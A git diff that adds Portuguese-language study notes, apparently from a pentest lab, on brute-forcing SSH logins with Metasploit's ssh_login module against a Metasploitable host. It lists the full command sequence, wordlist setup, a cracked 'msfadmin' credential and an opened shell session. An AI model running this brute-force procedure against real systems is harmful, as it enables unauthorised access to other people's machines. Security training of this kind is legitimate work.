@@ -27,5 +27,26 @@ run # para rodar o exploit e causar tela azul no hosts remoto
 
 
 # Explorando falhas no ssh
+msfconsole
+search ssh_login  #para esse uso será necessário lista de usuário e senha para realizar o ataque de força bruta
+use auxiliary/scanner/ssh/ssh_login   # entra no exploit, agora crie a wordd list com senhas e usuários
+nano senhas.txt  # cria e abre o arquivo senhas.txt, insira as possiveis senhas nesse arquivo o cole de um 
+# dicionário de senhas, ctrl o para salvar e enter, e ctrl x para sair.
+nano usuario.txt #faça o mesmo do que foi feito para senhas porém para usuários
+set rhosts 192.168.0.108  #aponta para o host que será explorado
+set USER_FILE /home/kali/usuario.txt #aponta para o arquivo que será usado para lista de usuários
+set PASS_FILE /home/kali/senhas.txt #aponta para o arquivo que será usado para lista de senhas
+exploit  #inicia o ataque de brute force, necessário que o caminho da pasta e arquivos esteja correto. Se
+#aparecer o resultado similar ao abaixo significa que deu serto.
+
+192.168.0.108:22 - Starting bruteforce
+[+] 192.168.0.108:22 - Success: 'msfadmin:msfadmin' 'uid=1000(msfadmin) gid=1000(msfadmin) groups=4(adm),20(dialout),24(cdrom),25(floppy),29(audio),30(dip),44(video),46(plugdev),107(fuse),111(lpadmin),112(admin),119(sambashare),1000(msfadmin) Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux '
+[*] SSH session 1 opened (192.168.0.106:41871 -> 192.168.0.108:22) at 2026-12-06 16:21:49 -0300
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+
+sessions # comando para verificar as sessões
+sessions 1 # comando para iniciar a interação com o host
+
 
 
